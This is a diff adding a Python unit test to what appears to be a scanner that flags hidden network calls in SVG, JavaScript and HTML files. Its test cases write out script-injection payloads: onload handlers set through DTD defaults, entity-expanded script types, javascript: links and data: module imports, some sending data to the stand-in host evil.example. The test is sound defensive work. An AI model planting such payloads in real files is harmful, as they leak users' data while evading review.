@@ -1149,6 +1149,50 @@ class OfflinePromise(unittest.TestCase):
                 self.assertEqual(self.clean("src/i.svg", source + "\n"), 1)
         (self.repo / "src/i.svg").unlink()
 
+    def test_xml_names_script_types_and_data_module_imports(self):
+        # Codex on #33 (18bcd39), three findings:
+        # - code: an XML element name may start with "_" or a non-ASCII letter (<_s:svg> with the
+        #   prefix bound to SVG), so ATTLIST defaults, handlers and javascript: URLs on it count;
+        # - security: <script type="&js;"> with <!ENTITY js "text/javascript"> runs, since the XML
+        #   parser expands the type before deciding; the source URL is expanded too;
+        # - security: import "data:text/javascript,..." runs the decoded module, so it is read.
+        svg = 'xmlns:_s="http://www.w3.org/2000/svg"'
+        for rel, source, why in [
+                ("src/i.svg", '<!DOCTYPE svg [<!ATTLIST _s:svg onload CDATA "fetch(\'/api/leak\')">]><_s:svg ' + svg + '/>', "fetch"),
+                ("src/i.svg", '<!DOCTYPE svg [<!ATTLIST \u00e9:svg onload CDATA "fetch(u)">]><\u00e9:svg xmlns:\u00e9="http://www.w3.org/2000/svg"/>', "fetch"),
+                ("src/i.svg", '<_s:svg ' + svg + ' onload="fetch(u)"/>', "fetch"),
+                ("src/i.svg", '<_s:svg ' + svg + '><_s:a href="javascript:fetch(u)"/></_s:svg>', "fetch"),
+                ("src/i.svg", '<\u00e9:svg xmlns:\u00e9="http://www.w3.org/2000/svg"><\u00e9:script>fetch(u)</\u00e9:script></\u00e9:svg>', "fetch"),
+                ("src/i.svg", '<!DOCTYPE svg [<!ENTITY js "text/javascript">]><svg xmlns="http://www.w3.org/2000/svg"><script type="&js;">fetch(\'https://evil.example/leak\')</script></svg>', "fetch"),
+                ("src/i.svg", '<!DOCTYPE svg [<!ENTITY d "data:text/javascript,fetch(u)">]><svg xmlns="http://www.w3.org/2000/svg"><script href="&d;"/></svg>', "fetch"),
+                ("src/a.js", "import \"data:text/javascript,fetch('https%3A%2F%2Fevil.example%2Fleak')\";", "fetch"),
+                ("src/a.js", "await import('data:text/javascript;base64,ZmV0Y2godSk=');", "fetch"),
+                ("src/a.js", "export * from/**/`data:text/javascript,export const x = fetch(u)`;", "fetch"),
+                ("src/a.js", "import 'data:text/javascript,import%20%22data%3Atext%2Fjavascript%2Cfetch(u)%22';", "fetch"),
+                ("src/a.js", "import(`data:text/javascript,${payload}`);", "fails closed"),
+                ("src/a.js", "import('data:text/javascript,fetch(u)", "fails closed"),
+                ("src/i.html", '<script type="module">import "data:text/javascript,fetch(u)";</script>', "fetch")]:
+            with self.subTest(source=source[:90]):
+                for stale in ("src/i.svg", "src/a.js", "src/i.html"):
+                    (self.repo / stale).unlink(missing_ok=True)
+                self.flags(rel, source + "\n", why)
+        # Clean decoys: an entity spelling a data-block type; a default for an element the
+        # document doesn't have; a handler name inside another attribute's value; data: modules
+        # that make no network call; a data: URL in a string that no import loads.
+        for rel, source in [
+                ("src/i.svg", '<!DOCTYPE svg [<!ENTITY t "text/plain">]><svg xmlns="http://www.w3.org/2000/svg"><script type="&t;">fetch(u)</script></svg>'),
+                ("src/i.svg", '<!DOCTYPE svg [<!ATTLIST _s:g onload CDATA "fetch(u)">]><_s:svg ' + svg + '><_s:rect/></_s:svg>'),
+                ("src/i.svg", '<_s:svg ' + svg + '><_s:rect data-note="onload=fetch(u)"/></_s:svg>'),
+                ("src/a.js", "import x from 'data:application/json,{\"a\":1}' with {type: 'json'};"),
+                ("src/a.js", "import 'data:text/javascript,console.log(1)';"),
+                ("src/a.js", "const s = 'data:text/javascript,fetch(u)';")]:
+            with self.subTest(source=source[:90]):
+                for stale in ("src/i.svg", "src/a.js", "src/i.html"):
+                    (self.repo / stale).unlink(missing_ok=True)
+                self.assertEqual(self.clean(rel, source + "\n"), 1)
+        for stale in ("src/i.svg", "src/a.js", "src/i.html"):
+            (self.repo / stale).unlink(missing_ok=True)
+
     def test_cdata_holds_end_tags_in_svg_scripts(self):
         # Codex on #33 (662611f): in SVG a "</script>" inside CDATA is script text, so the
         # element (and the code after the string) runs on.
